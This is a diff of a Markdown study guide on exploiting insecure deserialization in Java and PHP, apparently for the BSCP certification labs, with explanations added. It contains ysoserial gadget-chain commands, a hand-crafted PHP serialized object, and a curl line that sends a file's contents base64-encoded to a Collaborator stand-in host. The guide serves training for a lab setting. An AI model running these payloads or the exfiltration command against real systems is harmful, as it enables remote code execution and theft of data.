@@ -1,10 +1,10 @@
 # Insecure Deserialization
 
-[← Back to index](../README.md) · Stage 3 (read the file)
+[← Back to index](../README.md) · Stage 3 (read the secret) · Read the [mindset page](../methodology/mindset.md) first.
 
-When an app rebuilds objects from attacker-controlled bytes, a crafted object can trigger code during reconstruction — usually RCE, which reads `/home/carlos/secret` for you.
+**Why it exists:** serialization turns an object into a string to store/transmit; *de*serialization rebuilds the object from that string. If the app rebuilds an object from a string **you control**, you can craft a string that, *during reconstruction*, triggers code the developer never intended — because deserialization routines run constructor/magic methods on the data. On BSCP that's usually your Stage-3 route: a crafted object → RCE → read `/home/carlos/secret`.
 
-> **The one rule:** **Fingerprint** the format → **confirm** it's deserialized (a URLDNS/Collaborator probe proves the sink at zero risk) → pick the **gadget chain** for that stack → **deliver** it. Never fire a chain blind.
+> **The one rule:** **fingerprint** the format → **confirm** it's deserialized (a zero-risk probe) → pick the **gadget chain** for that stack → **deliver** it. Never fire a chain blind — confirm the sink first.
 
 ## Decision tree
 
@@ -13,73 +13,63 @@ flowchart TD
   A["Find a serialized blob: cookie / field / token"] --> B{"Fingerprint the bytes"}
   B -->|rO0 or AC ED| JAVA["Java"]
   B -->|O: or a:| PHP["PHP"]
-  B -->|AAEAAA or __type| NET[".NET"]
-  B -->|BAh| RUBY["Ruby"]
+  B -->|AAEAAA / __type| NET[".NET"]
   JAVA --> JC{"Confirm: URLDNS to Collaborator"}
-  JC -->|hit| YSO["ysoserial gadget chain"]
-  PHP --> PC["Craft magic-method object"]
-  NET --> NG["ysoserial.net gadget"]
-  YSO --> RCE["RCE: cat /home/carlos/secret"]
+  JC -->|DNS hit| YSO["ysoserial gadget chain"]
+  PHP --> PC["Craft a magic-method object"]
+  YSO --> RCE["RCE -> cat /home/carlos/secret"]
   PC --> RCE
-  NG --> RCE
 ```
 
-## 1. Spot & fingerprint
+## 1. Spot & fingerprint — why the bytes give it away
 
-| Stack | Looks like | Notes |
+Serialized blobs hide in cookies, hidden fields, and tokens, and each stack has a recognisable prefix because the format is standardised:
+
+| Stack | Looks like | Why |
 |---|---|---|
-| Java | `rO0AB...` (base64) / `AC ED 00 05` | Most common; base64 or base64+gzip |
-| PHP | `O:4:"User":...` / `a:2:{...}` | Human-readable; `O:`=object, `a:`=array |
-| .NET | `AAEAAAD/////` / JSON `__type` / `VIEWSTATE` | BinaryFormatter / Json.NET / LosFormatter |
-| Ruby | `BAh...` (base64) / `\x04\x08` | Marshal format |
+| Java | `rO0AB...` (base64) / `AC ED 00 05` | the base64 of Java's fixed stream header |
+| PHP | `O:4:"User":...` / `a:2:{...}` | human-readable: `O:`=object, `a:`=array, with type/length prefixes |
+| .NET | `AAEAAAD/////` / JSON `__type` | BinaryFormatter / Json.NET markers |
 
-## 2. Confirm it's deserialized
+## 2. Confirm it's actually deserialized — the zero-risk probe
 
-- **Tamper test:** change a property/byte and resend; an error or changed behaviour proves parsing. (PHP: editing a readable `admin` flag sometimes escalates on its own.)
-- **Zero-risk probe (Java):** URLDNS has no dependencies — a DNS hit confirms the sink without running code.
-
+**Why confirm first:** firing a full RCE gadget blind wastes time if the data isn't even deserialized (or the gadget doesn't match the classpath). Prove the sink cheaply:
+- **Tamper test:** change a byte/property and resend — a deserialization error or changed behaviour proves the blob is parsed server-side. (In PHP, editing a readable `admin` flag sometimes escalates on its own.)
+- **Java URLDNS:** this gadget has *no library dependencies* — it only triggers a DNS lookup, so a Collaborator hit confirms "yes, this is deserialized" without running code.
 ```bash
-java -jar ysoserial.jar URLDNS "http://ID.COLLAB/" | base64
+java -jar ysoserial.jar URLDNS "http://ID.COLLAB/" | base64    # DNS hit = confirmed sink
 ```
 
-## 3. PHP object injection
+## 3. PHP object injection — why magic methods fire
 
+**Why it works:** PHP runs *magic methods* automatically during an object's lifecycle — `__wakeup()` on deserialize, `__destruct()` on cleanup, `__toString()` when used as a string. If a class present in the app has a dangerous action in one of these, you craft an object of that class with properties that trigger it. PHP's format is editable by hand:
 ```php
 O:4:"User":2:{s:8:"username";s:6:"carlos";s:7:"isAdmin";b:1;}
-// edit property values; fix each string's s:N: byte count
+// fix each string's s:N: byte count after editing; point a property at a gadget class
 ```
-- Trigger a **magic method**: `__wakeup()` (on deserialize), `__destruct()` (cleanup), `__toString()`.
-- Chain a gadget class present in the app (often leaked via source / `.git`). No source → **PHAR** deserialization via a filesystem function.
+No source for gadget classes? **PHAR deserialization** triggers it via a filesystem function on a crafted archive.
 
-## 4. Java with ysoserial
+## 4. Java with ysoserial — why a "gadget chain"
 
+**Why a chain:** no single class gives RCE; instead you chain existing library classes (CommonsCollections, etc.) whose methods call each other until one executes a command. `ysoserial` builds these for you — you just need the right library on the target's classpath.
 ```bash
-java -jar ysoserial.jar CommonsCollections4 \
-  'cat /home/carlos/secret > /var/www/images/s.txt' | base64 -w0
-# rotate chains if the lib is unknown:
-# CommonsCollections2/3/4 · CommonsBeanutils1 · Hibernate1 · Jdk7u21
+java -jar ysoserial.jar CommonsCollections4 'cat /home/carlos/secret > /var/www/images/s.txt' | base64 -w0
+# unknown library? rotate: CommonsCollections2/3/4 · CommonsBeanutils1 · Hibernate1 · Jdk7u21
 ```
-Match the original transport encoding (base64, gzip). **Java Deserialization Scanner** / **GadgetProbe** help narrow the chain.
+Match the original transport encoding (base64, sometimes gzip). **GadgetProbe** / **Java Deserialization Scanner** narrow which chain the classpath supports.
 
-## 5. .NET & Ruby
+## 5. Turn RCE into the file read
 
-```bash
-# .NET
-ysoserial.exe -g ObjectDataProvider -f Json.Net -c "cat /home/carlos/secret"
-# Ruby — a version-appropriate universal Marshal gadget
-```
-
-## 6. Turn RCE into the file read
-
+You rarely get command output directly, so route it somewhere readable:
 ```bash
 cat /home/carlos/secret > /var/www/images/s.txt   # then GET /image?filename=s.txt
 curl https://ID.COLLAB/?d=$(cat /home/carlos/secret|base64)   # out-of-band
 ```
 
-## Troubleshooting
+## Failure modes
 
-- **Fired blind, nothing** → confirm with URLDNS first; the chain may not match the classpath.
-- **Wrong chain** → rotate CommonsCollections2/3/4, BeanUtils; use GadgetProbe.
-- **Encoding mismatch** → re-apply the exact base64/gzip/URL encoding of the original blob.
-- **PHP length prefixes** → fix `s:N:` byte counts after editing a string.
-- **No command output** → expected; write to the webroot or exfil via Collaborator.
+- **Fired blind, nothing happened** → you skipped confirmation; run URLDNS first — the chain may not match the classpath.
+- **Wrong chain** → rotate CommonsCollections2/3/4, BeanUtils; use GadgetProbe to narrow it.
+- **Encoding mismatch** → re-apply the *exact* base64/gzip/URL encoding the original blob used, or the parser rejects it.
+- **PHP object rejected** → a `s:N:` byte count is wrong after your edit; recount the string length.
+- **No command output** → expected; write to the web root or exfil via Collaborator.
